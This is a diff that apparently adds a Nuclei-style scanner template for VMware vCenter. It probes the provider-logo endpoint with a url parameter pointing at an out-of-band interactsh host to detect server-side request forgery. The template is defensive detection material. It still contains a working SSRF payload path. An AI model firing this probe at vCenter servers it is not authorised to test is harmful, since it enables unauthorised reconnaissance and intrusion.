@@ -1,0 +1,31 @@
+id: vmware-vcenter-ssrf
+info:
+  name: VMware vCenter - Server-Side Request Forgery/Local File Inclusion/Cross-Site Scripting
+  severity: critical
+  tags:
+  - ssrf
+  - lfi
+  - xss
+  - oast
+  - vcenter
+  - vmware
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/ui/vcav-bootstrap/rest/vcav-providers/provider-logo?url=https://{{interactsh-url}}'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
+  - type: word
+    part: all
+    condition: or
+    words:
+    - 'User-Agent: Java'
+fingerprint:
+  technologies:
+  - vmware
